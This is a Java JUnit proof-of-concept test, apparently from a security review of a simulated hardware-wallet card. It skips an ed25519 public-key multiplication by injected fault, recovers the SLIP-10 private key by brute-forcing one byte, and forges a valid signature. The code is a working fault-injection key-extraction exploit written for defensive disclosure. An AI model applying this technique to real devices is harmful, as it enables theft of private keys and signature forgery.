@@ -1,0 +1,116 @@
+// SPDX-FileCopyrightText: 2026 QuantX
+// SPDX-License-Identifier: AGPL-3.0-or-later
+package org.qntx.card.review5;
+
+import static org.junit.jupiter.api.Assertions.assertEquals;
+
+import java.util.Arrays;
+import java.util.Map;
+import org.junit.jupiter.api.Test;
+import org.qntx.card.sim.Agent;
+import org.qntx.card.sim.Fault;
+
+/**
+ * Review5 PoC: skipping the Wei25519 multiplication in ed25519 PUBLIC_KEY exposes all but the first
+ * byte of the leaf SLIP-10 key in the public response; 256 trials recover that byte.
+ */
+final class PublicKeyEdMulBaseSkipTest {
+
+    @Test
+    void skippedMultiplicationReleasesTheSlip10Key() throws Exception {
+        for (String semantics : new String[] {"copy", "read"}) {
+            Poc5.ChildOut r = Poc5.child(PublicKeyEdMulBaseSkipTest.class, ";ext", semantics);
+            Poc5.saveEvidence(getClass().getSimpleName() + "-" + semantics, r.out());
+            Map<String, String> v = r.values();
+            assertEquals(0, r.exit(), r.out());
+            assertEquals("9000", v.get("SW"), r.out());
+            assertEquals("true", v.get("BYTE0_FOUND"), r.out());
+            assertEquals("true", v.get("KEY_EQ_HOST"), r.out());
+            assertEquals("true", v.get("FORGE_BC_VERIFIES"), r.out());
+        }
+    }
+
+    public static void main(String[] args) {
+        Poc5.Site site =
+                Poc5.site(
+                        "org.qntx.card.Derivation",
+                        "publicKey",
+                        "org/qntx/card/Wei25519",
+                        "mulBase",
+                        1);
+        System.out.println("SITE_WEAVING=" + Agent.siteWeaving());
+        System.out.println("INVOKE_SITE=" + site.key());
+        System.out.println("INVOKE_TARGET=" + site.target());
+
+        Ca5 ca = Ca5.generate();
+        Session5 card = PublicTree5.provisioned(ca, "MAIN");
+        Session5.R5 honest = card.publicKey(1, SecretLeak5.ED_ACCOUNT);
+        H5.Node hostLeaf = H5.slip10Derive(PublicTree5.SEED, SecretLeak5.ED_ACCOUNT);
+        byte[] honestEnc = SecretLeak5.edPublicEncFromWei(honest.data());
+        System.out.println("CONTROL_SW=" + PublicTree5.sw(honest.sw()));
+        System.out.println(
+                "CONTROL_EQ_HOST="
+                        + SecretLeak5.eq(honest.data(), H5.ed25519PublicWei(hostLeaf.k())));
+
+        Fault.reset();
+        Fault.armSite(site.key(), 1, Fault.SITE_SKIP);
+        Session5.R5 out = card.publicKey(1, SecretLeak5.ED_ACCOUNT);
+        Fault.reset();
+        System.out.println("SW=" + PublicTree5.sw(out.sw()));
+        System.out.println("OUT_LEN=" + (out.data() == null ? -1 : out.data().length));
+        System.out.println(
+                "OUT_TAIL_EQ_HOST_KEY_SHIFTED="
+                        + (out.data() != null
+                                && out.data().length == 64
+                                && Arrays.equals(
+                                        Arrays.copyOfRange(out.data(), 0, 31),
+                                        Arrays.copyOfRange(hostLeaf.k(), 1, 32))));
+
+        byte[] recovered = null;
+        int found = -1;
+        if (out.data() != null && out.data().length == 64) {
+            for (int b = 0; b < 256; b++) {
+                byte[] candidate = new byte[32];
+                candidate[0] = (byte) b;
+                System.arraycopy(out.data(), 0, candidate, 1, 31);
+                if (Arrays.equals(H5.ed25519PublicWei(candidate), honest.data())) {
+                    recovered = candidate;
+                    found = b;
+                    break;
+                }
+            }
+        }
+        System.out.println("BYTE0_FOUND=" + (recovered != null));
+        System.out.println("BYTE0=" + found);
+        System.out.println("KEY_EQ_HOST=" + SecretLeak5.eq(recovered, hostLeaf.k()));
+        byte[] forgery =
+                recovered == null ? null : SecretLeak5.bcEdSign(recovered, SecretLeak5.MESSAGE);
+        boolean verifies =
+                forgery != null && SecretLeak5.bcEdVerify(honestEnc, SecretLeak5.MESSAGE, forgery);
+        System.out.println("FORGE_BC_VERIFIES=" + verifies);
+
+        probe(card, site, "SKIP", -1, hostLeaf.k());
+        probe(card, site, "FORCE0", 0, hostLeaf.k());
+        probe(card, site, "FORCE65", 65, hostLeaf.k());
+    }
+
+    private static void probe(
+            Session5 card, Poc5.Site site, String label, int forced, byte[] hostKey) {
+        Fault.reset();
+        if (forced < 0) {
+            Fault.armSite(site.key(), 1, Fault.SITE_SKIP);
+        } else {
+            Fault.armSite(site.key(), 1, Fault.SITE_FORCED, (short) forced);
+        }
+        Session5.R5 out = card.publicKey(1, SecretLeak5.ED_ACCOUNT);
+        Fault.reset();
+        boolean leaks =
+                out.data() != null
+                        && out.data().length == 64
+                        && Arrays.equals(
+                                Arrays.copyOfRange(out.data(), 0, 31),
+                                Arrays.copyOfRange(hostKey, 1, 32));
+        System.out.println("MODE_" + label + "_SW=" + PublicTree5.sw(out.sw()));
+        System.out.println("MODE_" + label + "_LEAKS_KEY=" + leaks);
+    }
+}
